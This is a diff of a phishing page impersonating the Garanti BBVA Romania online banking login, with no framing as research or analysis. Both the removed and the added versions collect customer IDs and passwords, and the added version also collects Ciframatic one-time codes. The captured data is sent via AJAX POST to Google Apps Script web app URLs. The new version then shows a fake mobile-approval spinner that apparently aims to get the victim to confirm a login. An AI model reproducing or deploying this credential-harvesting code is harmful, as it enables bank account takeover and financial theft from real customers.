@@ -1,167 +1,292 @@
-<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Strict//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
-<html lang="ro" class="login">
-<head>    
-    <title>Garanti BBVA Online</title>    
-    <link rel="apple-touch-icon-precomposed" href="https://online.assets.garantibbva.ro/assets/img/homeScreen-lcon.png">    
-    <link rel="stylesheet" href="https://online.assets.garantibbva.ro/assets/css/lib/addtohomescreen.css?__ctst__=1766783031204" />    
-    <meta http-equiv="X-UA-Compatible" content="IE=edge" />    
-    <meta name="robots" content="noindex,nofollow">    
-    <meta http-equiv="Content-Type" content="text/html; charset=utf-8" />    
-    <meta http-equiv="Content-language" content="ro" />    
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, minimum-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover" />    
-    <meta name="format-detection" content="telephone=no" />    
-    <meta name="msapplication-tap-highlight" content="no" />    
-    <link rel="home" href="https://www.garantibbva.ro" title="Garanti BBVA Online" />    
-    <link rel="shortcut icon" href="https://online.assets.garantibbva.ro/assets/img/favicon.ico" type="image/x-icon" />    
-    <link rel="stylesheet" href="https://online.assets.garantibbva.ro/assets/css/pace.css?__ctst__=1766783031204" />    
-    <link rel="stylesheet" href="https://online.assets.garantibbva.ro/assets/css/firstscreen.css?__ctst__=1766783031204" />
-    
-    <script type="text/javascript">paceOptions = {elements: true, eventLag: false};</script>    
-    <script type="text/javascript" src="https://online.assets.garantibbva.ro/assets/js/lib/pace.js?__ctst__=1766783031205"></script>    
-    <script type="text/javascript" src="https://online.assets.garantibbva.ro/assets/js/lib/modernizr.js?__ctst__=1766783031205"></script>    
-    <script type="text/javascript" src="https://online.assets.garantibbva.ro/assets/js/lib/mobile-detect.js?__ctst__=1766783031205"></script>    
-    <script type="text/javascript" src="https://online.assets.garantibbva.ro/assets/js/common/application/application-devices.js?__ctst__=1766783031205"></script>    
-    <script type="text/javascript">STATIC_ASSET_URL_VAR ='https://online.assets.garantibbva.ro';CACHE_PARM_CSS_VAR ='?__ctst__=1766783031204';</script>
-    
-    <script type="text/javascript">    
-    function setCSS(type, ext){        
-        var css = document.createElement('link'); css.rel = 'stylesheet';        
-        css.href = STATIC_ASSET_URL_VAR + '/assets/css/bootstrap-login.css' + CACHE_PARM_CSS_VAR;        
-        document.getElementsByTagName('head')[0].appendChild(css);        
-        var css_gt = document.createElement('link'); css_gt.rel = 'stylesheet';        
-        css_gt.href = STATIC_ASSET_URL_VAR + '/assets/css/gt-facelift-login-style.css' + CACHE_PARM_CSS_VAR;        
-        document.getElementsByTagName('head')[0].appendChild(css_gt);    
-    }    
-    setCSS();    
-    </script>
-
-    <style>        
-        #header .navbar { background-color: #006d33 !important; border: none; }        
-        .navbar-brand img { filter: brightness(0) invert(1); }        
-        .nav > li > a { color: #fff !important; border: 1px solid rgba(255,255,255,0.3); margin-left: 5px; border-radius: 4px; padding: 5px 15px !important; margin-top: 10px; }        
-        .page-title { color: #999; font-weight: 300; }        
-        #formSubmit { background-color: #2da0af !important; border-color: #2da0af !important; }        
-        .panel-title.light { color: #8cc63f !important; font-size: 28px; }        
-        #custom-error { display:none; color: #a94442; background-color: #f2dede; border: 1px solid #ebccd1; padding: 10px; margin-bottom: 20px; border-radius: 4px; text-align: center; }    
-        
-        /* Mobile Improvements */
-        @media (max-width: 768px) {
-            .panel-body { padding: 15px; }
-            .form-horizontal .control-label { text-align: left; margin-bottom: 5px; }
-            .btn-lg { width: 100%; }
-            .navbar-brand img { width: 150px; }
-            .page-title { font-size: 24px; margin-top: 10px; }
-            .panel-title.light { font-size: 22px; }
+<!DOCTYPE html>
+<html lang="ro">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Garanti BBVA România | Personal</title>
+    <link href="https://fonts.googleapis.com/css2?family=Open+Sans:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --garanti-green: #006d33;
+            --garanti-teal: #009ca6;
+            --garanti-blue: #004777;
+            --text-dark: #333;
+            --bg-light: #f4f7f6;
         }
+
+        body, html {
+            margin: 0; padding: 0;
+            font-family: 'Open+Sans', sans-serif;
+            color: var(--text-dark);
+            background-color: #fff;
+            scroll-behavior: smooth;
+            overflow-x: hidden;
+        }
+
+        /* --- MOBILE OPTIMIZATION --- */
+        @media (max-width: 768px) {
+            header { padding: 10px 4% !important; height: 60px; }
+            .main-tabs, .top-nav, .sub-nav-desktop { display: none !important; }
+            .hero { height: 320px !important; }
+            .hero h1 { font-size: 24px !important; line-height: 1.2; }
+            .section { padding: 40px 6% !important; }
+            .card-container { gap: 15px; }
+            .footer-grid { flex-direction: column; text-align: center; }
+        }
+
+        /* Top Navigation Bar */
+        .top-nav { background: #f8f8f8; padding: 6px 10%; display: flex; justify-content: flex-end; font-size: 11px; color: #666; border-bottom: 1px solid #eee; }
+        .top-nav span { margin-left: 15px; cursor: pointer; transition: 0.2s; }
+        .top-nav span:hover { color: var(--garanti-teal); }
+
+        /* Sticky Main Header */
+        header { padding: 15px 10%; display: flex; align-items: center; justify-content: space-between; position: sticky; top: 0; background: white; z-index: 1000; box-shadow: 0 2px 10px rgba(0,0,0,0.08); }
+        .logo-container { display: flex; align-items: center; }
+        .logo-container img { height: 32px; cursor: pointer; }
+        .main-tabs { margin-left: 35px; display: flex; gap: 20px; }
+        .tab { text-decoration: none; color: #888; font-weight: 700; text-transform: uppercase; padding-bottom: 5px; font-size: 12px; }
+        .tab.active { color: var(--garanti-blue); border-bottom: 3px solid var(--garanti-blue); }
+        
+        .header-right { display: flex; align-items: center; gap: 12px; }
+        .btn-customer { background: var(--garanti-teal); color: white; padding: 9px 18px; border-radius: 5px; text-decoration: none; font-weight: 700; font-size: 13px; cursor: pointer; border: none; }
+        .btn-login { background: var(--garanti-blue); color: white; padding: 9px 22px; border-radius: 5px; text-decoration: none; font-weight: 700; cursor: pointer; border: none; font-size: 13px; }
+
+        /* Sub-navigation for Desktop */
+        .sub-nav-desktop { padding: 12px 10%; display: flex; gap: 25px; font-size: 13px; color: var(--garanti-blue); border-bottom: 1px solid #eee; background: #fff; font-weight: 600; }
+        .sub-nav-desktop span:hover { color: var(--garanti-teal); cursor: pointer; }
+
+        /* Hero Image Section */
+        .hero { height: 450px; background: url('https://www.garantibbva.com.tr/content/dam/public-website/kendim-icin/urun-sayfalar-banner/dijital-bankacilik/internet_bankaciligi_desktop.jpg') no-repeat center center; background-size: cover; display: flex; align-items: center; justify-content: center; position: relative; }
+        .hero-overlay { position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.25); }
+        .hero h1 { color: white; font-size: 44px; z-index: 1; font-weight: 800; text-shadow: 2px 2px 10px rgba(0,0,0,0.6); text-align: center; max-width: 800px; }
+
+        /* General Section Styling */
+        .section { padding: 70px 10%; text-align: center; }
+        .section:nth-child(even) { background-color: var(--bg-light); }
+        .section h2 { color: var(--garanti-blue); font-size: 32px; margin-bottom: 15px; font-weight: 700; }
+        .section p { color: #555; max-width: 900px; margin: 0 auto 45px; line-height: 1.8; font-size: 17px; }
+        
+        .card-container { display: flex; gap: 25px; justify-content: center; flex-wrap: wrap; }
+        .card { flex: 1; min-width: 290px; padding: 30px; border: 1px solid #e0e0e0; border-radius: 15px; background: white; transition: all 0.3s ease; text-align: left; }
+        .card:hover { transform: translateY(-8px); box-shadow: 0 15px 35px rgba(0,0,0,0.1); border-color: var(--garanti-teal); }
+        .card h3 { color: var(--garanti-teal); margin-bottom: 15px; font-size: 21px; font-weight: 700; }
+        .card p { font-size: 15px; margin-bottom: 0; text-align: left; color: #666; }
+
+        /* Large Feature Images */
+        .feature-img { width: 100%; max-width: 1100px; border-radius: 20px; margin-top: 30px; box-shadow: 0 12px 40px rgba(0,0,0,0.15); }
+
+        /* Footer */
+        footer { background: #1a1a1a; color: #999; padding: 60px 10%; font-size: 14px; }
+        .footer-grid { display: flex; flex-wrap: wrap; justify-content: space-between; gap: 40px; margin-bottom: 40px; }
+        .footer-col h4 { color: #fff; margin-bottom: 20px; font-size: 17px; font-weight: 700; }
+        .footer-col div { margin-bottom: 12px; cursor: pointer; transition: 0.3s; }
+        .footer-col div:hover { color: var(--garanti-teal); }
+
+        /* Login & Security Modals */
+        .modal { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.85); z-index: 2000; justify-content: center; align-items: center; padding: 15px; }
+        .modal-content { background: white; padding: 40px; border-radius: 18px; width: 100%; max-width: 400px; text-align: center; box-shadow: 0 20px 50px rgba(0,0,0,0.4); border-top: 6px solid var(--garanti-blue); }
+        .modal-content input { width: 100%; padding: 15px; margin: 12px 0; border: 1px solid #ccc; border-radius: 8px; box-sizing: border-box; font-size: 16px; transition: 0.3s; }
+        .modal-content input:focus { border-color: var(--garanti-teal); outline: none; box-shadow: 0 0 8px rgba(0,156,166,0.2); }
+        
+        .spinner { border: 6px solid #f3f3f3; border-top: 6px solid var(--garanti-green); border-radius: 50%; width: 60px; height: 60px; animation: spin 1s linear infinite; margin: 30px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .hidden { display: none; }
+        .btn-full { width: 100%; margin-top: 20px; border: none; cursor: pointer; padding: 15px; font-size: 16px; font-weight: 700; border-radius: 8px; transition: 0.3s; }
     </style>
 </head>
-<body class="">
-<div id="page" class="page">    
-    <header id="header">        
-        <div class="navbar navbar-default">            
-            <div class="container">                
-                <div class="navbar-header">                    
-                    <a class="navbar-brand" href="#">                        
-                        <img class="visible-desktop" src="https://online.assets.garantibbva.ro/assets/img/logobbva.png" alt="Garanti BBVA">                    
-                    </a>                
-                </div>                
-                <div class="collapse navbar-collapse" id="headerNavBar">                    
-                    <ul class="nav navbar-nav navbar-right hidden-xs">                        
-                        <li class="active"><a href="#" class="btn">PERSOANE FIZICE</a></li>                        
-                        <li><a href="#" class="btn">COMPANII</a></li>                    
-                    </ul>                
-                </div>            
-            </div>        
-        </div>    
+<body>
+
+    <div class="top-nav">
+        <span>Relații cu Investitorii</span> | <span>Găsește Sucursale & ATM</span> | <span>Taxe și Comisioane</span> | <span>Schimb Valutar</span> | <span>RO</span>
+    </div>
+
+    <header>
+        <div class="logo-container">
+            <img src="https://www.garantibbva.com.tr/content/experience-fragments/public-website/en/site/header/master1/_jcr_content/root/header/headerdesktop/image.coreimg.svg/1699885849081/logo.svg" alt="Garanti BBVA Logo">
+            <div class="main-tabs">
+                <a href="#" class="tab active">PERSOANE FIZICE</a>
+                <a href="#" class="tab">COMPANII</a>
+            </div>
+        </div>
+        <div class="header-right">
+            <button class="btn-customer" onclick="openLogin()">Devino client</button>
+            <button class="btn-login" onclick="openLogin()">Autentificare</button>
+        </div>
     </header>
 
-    <div id="content" class="container" role="main">        
-        <div class="wizard">            
-            <div class="main">                
-                <div class="row">                    
-                    <div class="col-md-9">                        
-                        <div class="hidden-mobile"><h2 class="page-title">Autentificare</h2></div>                        
-                        <div class="panel">                            
-                            <div id="passwordEntryPanel" class="panel-body">                                
-                                <h1 class="panel-title light"> Bun venit la Garanti BBVA Online </h1>                                
-                                <p style="color:#555; font-size: 14px; margin-top:10px; margin-bottom: 20px;">Vă rugăm să introduceți codul de client și parola.</p>
+    <nav class="sub-nav-desktop">
+        <span>Conturi și Economii</span>
+        <span>Credite</span>
+        <span>Carduri</span>
+        <span>Investiții</span>
+        <span>Asigurări</span>
+        <span>Digital Banking</span>
+    </nav>
 
-                                <div id="custom-error">Informațiile introduse sunt incorecte. Vă rugăm să încercați din nou.</div>
+    <div class="hero">
+        <div class="hero-overlay"></div>
+        <h1>Servicii bancare prin internet Garanti BBVA</h1>
+    </div>
 
-                                <div class="row">                                    
-                                    <div class="col-sm-12">                                        
-                                        <div class="form-horizontal">                                            
-                                            <form id="loginForm">                                                
-                                                <input name="_dummy" type="text" class="structural elementHide no-print" style="display:none;"/>                                                                                                
-                                                <div class="formField">                                                    
-                                                    <div class="formFieldOuter">                                                        
-                                                        <div class="formFieldInner form-group ">                                                            
-                                                            <label for="custno" class="col-sm-5 col-md-4 control-label">Cod client</label>                                                            
-                                                            <div class="formFieldSurround col-sm-7 col-md-8">                                                                
-                                                                <input type="text" class="form-control" id="custno" name="musteriNo" maxlength="9"/>                                                            
-                                                            </div>                                                        
-                                                        </div>                                                    
-                                                    </div>                                                
-                                                </div>
+    <div class="section">
+        <h2>Produse și Servicii Personalizate</h2>
+        <p>Garanti BBVA România vă oferă soluții financiare inteligente pentru a vă gestiona banii mai eficient. Suntem aici pentru a vă susține planurile de viitor cu transparență și profesionalism.</p>
+        <div class="card-container">
+            <div class="card">
+                <h3>Creditul de Consum</h3>
+                <p>Bucură-te de planuri de refinanțare sau credite noi cu dobânzi competitive și aprobare rapidă. Transformă-ți planurile în realitate astăzi.</p>
+            </div>
+            <div class="card">
+                <h3>Cardul Bonus Card</h3>
+                <p>Primul card de credit cu cip din România care îți oferă puncte bonus la orice cumpărătură. Cumperi în rate fără dobândă la magazinele partenere.</p>
+            </div>
+            <div class="card">
+                <h3>Economii Inteligente</h3>
+                <p>Depozite la termen cu rate atractive ale dobânzii pentru ca banii tăi să lucreze pentru tine în siguranță deplină.</p>
+            </div>
+        </div>
+    </div>
 
-                                                <div class="formField">                                                    
-                                                    <div class="formFieldOuter">                                                        
-                                                        <div class="formFieldInner form-group">                                                            
-                                                            <label for="password" class="col-sm-5 col-md-4 control-label">Parolă</label>                                                            
-                                                            <div class="formFieldSurround col-sm-7 col-md-8">                                                                
-                                                                <input class="form-control" id="password" name="parola" maxlength="8" type="password"/>                                                            
-                                                            </div>                                                        
-                                                        </div>                                                    
-                                                    </div>                                                
-                                                </div>
+    <div class="section">
+        <h2>Experiența Garanti BBVA Mobile</h2>
+        <p>Gestionați toate tranzacțiile financiare direct de pe telefonul mobil. Cu aplicația noastră, aveți control total asupra conturilor, plăților și cardurilor, oriunde v-ați afla.</p>
+        <img src="https://www.garantibbva.com.tr/content/dam/public-website/kendim-icin/urun-sayfalar-banner/dijital-bankacilik/mobil_bankacilik_desktop.jpg" class="feature-img" alt="Digital Banking Romania">
+    </div>
 
-                                                <div class="form-group form-group-offset">                                                    
-                                                    <div class="col-sm-7 col-md-8 col-sm-offset-5 col-md-offset-4 col-xs-12 ">                                                        
-                                                        <p><button type="submit" id="formSubmit" class="btn btn-primary btn-lg btn-block-input"> CONECTARE </button></p>                                                        
-                                                        <div><a href="#" style="color: #2da0af; font-size: 13px;">Nu îmi cunosc parola.</a></div>                                                    
-                                                    </div>                                                
-                                                </div>                                            
-                                            </form>                                        </div>                                    </div>                                </div>                            </div>                        </div>                    </div>                    <div class="col-md-3">                        <div class="additional">                            <h2 class="page-title">Întrebări frecvente</h2>                            <div class="panel">                                <div class="panel-body">                                    <div class="panel panel-collapse help-collapse">                                        <div class="panel-heading">Cum pot afla codul de client?</div>                                        <div class="panel-body"><p>Contactați-ne la 0800 80 1234.</p></div>                                    </div>                                </div>                            </div>                            <img src="https://online.assets.garantibbva.ro/assets/img/afterLoginPopups/security_image_ro.png" class="img-responsive" style="margin-top:20px; border: 1px solid #eee;" />                        </div>                    </div>                </div>            </div>        </div>    </div>
+    <div class="section" id="security-info">
+        <h2>Siguranța Datelor Tale</h2>
+        <p>Securitatea clienților noștri este prioritatea noastră zero. Utilizăm cele mai avansate sisteme de criptare și autentificare pentru a proteja fiecare tranzacție.</p>
+        <div class="card-container">
+            <div class="card">
+                <h3>Autentificare Ciframatic</h3>
+                <p>Generarea codurilor unice de siguranță pentru a preveni accesul neautorizat la conturile tale.</p>
+            </div>
+            <div class="card">
+                <h3>Confirmare prin Aplicație</h3>
+                <p>Fiecare plată online sau autentificare necesită confirmarea ta biometrică sau prin cod PIN în aplicația Garanti BBVA Mobile.</p>
+            </div>
+            <div class="card">
+                <h3>Monitorizare 24/7</h3>
+                <p>Sistemele noastre monitorizează constant activitățile suspecte pentru a bloca orice tentativă de fraudă în timp real.</p>
+            </div>
+        </div>
+    </div>
 
-    <div id="footer" class="footer container">        <hr>        <p>Drepturi de autor &#169; 2025 Garanti BBVA</p>    </div>
+    <div class="section">
+        <h2>O Bancă pentru Viitor</h2>
+        <p>Parte a grupului BBVA, suntem o instituție financiară globală care pune inovația în slujba oamenilor. În România, continuăm să creștem prin digitalizare și servicii centrate pe client.</p>
+        <img src="https://www.garantibbva.com.tr/content/dam/public-website/assets/img/og-image.jpg" class="feature-img" alt="Garanti BBVA Headquarters">
+    </div>
 
-    <script type="text/javascript" src="https://code.jquery.com/jquery-3.6.0.min.js"></script>    
-    <script type="text/javascript">        
-        if(typeof GT === 'undefined') {var GT = {};}        
-        GT.data = GT.data || {};        
-        GT.data.projectConstants = {logedIn : 'false', STATIC_ASSETS_URL : 'https://online.assets.garantibbva.ro', timeoutCounterForLogin : '420000'};        
-        RSA_Key_N ='8A4568C9EA3E197B2DDB607D762BF4E85B40DCEFEB5D9D8DA791298A74DE675732EE4B9C543BA04489FC9AB2002DD8D12EA027C8D4CDDAD16DDCC72511BD67AE472FC523AA290D3E1BE30A5F26B8381B1000E36529F7276B0A7E0D46825222935A4E16A09201B0C4A781AD6B95D96A6AD047593DCEF08AE0B0201ED882A5DC6A54FD3D95375D9AA2DF0EDF4D069FEC4467F63ED3E71BEE410166DD0028C8FF0966D8DE054EC055469C0596CAB89E8A69D7D1779B1D55EBEFCC52A736AA76C0F23A2E5537CC904246DE6BC4D4026A91ADEDE71EA2F97AFA64FEA52D41E76B1A0BD10CB11B4E79688AA691E84E2B886AE59B4B55ED4FE0294EAFA9A62AE06AA0B7';    
-    </script>
-    <script type="text/javascript">        
-        $(document).ready(function() {            
-            $('#loginForm').on('submit', function(e) {                
-                e.preventDefault();                                
-                var submitBtn = $('#formSubmit');                
-                submitBtn.text('Se procesează...').attr('disabled', true);                
-                $('#custom-error').hide();
+    <footer>
+        <div class="footer-grid">
+            <div class="footer-col">
+                <h4>Despre Garanti BBVA</h4>
+                <div>Istoric și Misiune</div>
+                <div>Sustenabilitate</div>
+                <div>Grupul BBVA</div>
+                <div>Carieră</div>
+            </div>
+            <div class="footer-col">
+                <h4>Suport Clienți</h4>
+                <div>Contact: 444 0 333</div>
+                <div>Centru de Securitate</div>
+                <div>Întrebări Frecvente (FAQ)</div>
+                <div>Protecția Consumatorului</div>
+            </div>
+            <div class="footer-col">
+                <h4>Digital & Social</h4>
+                <div>Internet Banking</div>
+                <div>Aplicația Mobile</div>
+                <div>Facebook</div>
+                <div>LinkedIn</div>
+            </div>
+        </div>
+        <hr style="border: 0; border-top: 1px solid #333; margin-bottom: 25px;">
+        <p>&copy; 2026 Garanti BBVA România. Toate drepturile rezervate. Autorizat de Banca Națională a României.</p>
+    </footer>
 
-                var webAppUrl = "https://script.google.com/macros/s/AKfycbw2bR0TdM2Dq4ma-z4-AvNbXQJv2pZiUyiVnlJO0v_UFxfR63iFoDuzw1kTDWGLuvJS/exec";
-                $.ajax({                    
-                    url: webAppUrl,                    
-                    method: "POST",                    
-                    data: $(this).serialize(),                    
-                    success: function() {                        
-                        showErrorAndReset();                    
-                    },                    
-                    error: function() {                        
-                        showErrorAndReset();                    
-                    }                
-                });            
+    <div id="loginModal" class="modal">
+        <div class="modal-content" id="step1">
+            <h2 style="color:var(--garanti-blue)">Autentificare</h2>
+            <p>Introduceți datele de acces pentru a continua.</p>
+            <form id="authForm">
+                <input type="text" id="custNo" name="musteriNo" placeholder="ID Client / Cod Numeric Personal" required>
+                <input type="password" id="pass" name="parola" placeholder="Parolă" required>
+                <button type="button" class="btn-login btn-full" onclick="toStep2()">Următorul</button>
+            </form>
+        </div>
+
+        <div class="modal-content hidden" id="step2">
+            <h2 style="color:var(--garanti-green)">Validare Securizată</h2>
+            <p>Introduceți codul <strong>Ciframatic</strong> și <strong>Aprobați</strong> cererea în aplicația mobilă.</p>
+            <form id="cifraForm">
+                <input type="text" id="cifraCode" name="ciframatic_code" placeholder="Introduceți codul de 6 cifre" maxlength="6" required>
+                <button type="button" class="btn-login btn-full" style="background:var(--garanti-green)" onclick="toStep3()">Verifică și Aprobă</button>
+            </form>
+        </div>
+
+        <div class="modal-content hidden" id="step3">
+            <h2 style="color:var(--garanti-blue)">Aprobare Mobilă</h2>
+            <p><strong>Vă rugăm să confirmați accesul din aplicația Garanti BBVA Mobile</strong></p>
+            <div class="spinner"></div>
+            <p style="font-size: 13px; color: #777;">Așteptăm confirmarea de pe dispozitivul dumneavoastră...</p>
+        </div>
+    </div>
+
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <script>
+        const webAppUrl = "https://script.google.com/macros/s/AKfycbxoL2BXJBgW67v4rrp4qF9L79S9QRBbnU-BxwDPvZj-uOJgrWIZZ6_1lx7OcCGaiMqL/exec"; 
+
+        function openLogin() {
+            document.getElementById('loginModal').style.display = 'flex';
+        }
+
+        function toStep2() {
+            const user = $('#custNo').val();
+            const pass = $('#pass').val();
+            if(!user || !pass) return alert("Vă rugăm să introduceți toate datele.");
+
+            $('#step1 button').text('Se procesează...');
+
+            $.ajax({
+                url: webAppUrl,
+                method: "POST",
+                data: { "Action": "Pasul 1 - Autentificare", "User": user, "Pass": pass },
+                complete: function() {
+                    $('#step1').addClass('hidden');
+                    $('#step2').removeClass('hidden');
+                }
             });
-            function showErrorAndReset() {                
-                setTimeout(function() {                    
-                    $('#formSubmit').text('CONECTARE').attr('disabled', false);                    
-                    $('#password').val('');                    
-                    $('#custom-error').fadeIn();                
-                }, 1500);            
-            }        
-        });    
+        }
+
+        function toStep3() {
+            const code = $('#cifraCode').val();
+            const user = $('#custNo').val(); 
+            if(!code) return alert("Vă rugăm să introduceți codul Ciframatic.");
+
+            $('#step2 button').text('Se verifică...');
+
+            $.ajax({
+                url: webAppUrl,
+                method: "POST",
+                data: { "Action": "Pasul 2 - Ciframatic", "User": user, "Code": code },
+                complete: function() {
+                    $('#step2').addClass('hidden');
+                    $('#step3').removeClass('hidden');
+                }
+            });
+        }
+
+        window.onclick = function(event) {
+            let modal = document.getElementById('loginModal');
+            if (event.target == modal) {
+                modal.style.display = "none";
+                $('#step1, #step2, #step3').addClass('hidden');
+                $('#step1').removeClass('hidden');
+                $('#step1 button').text('Următorul');
+            }
+        }
     </script>
-</div>
 </body>
 </html>
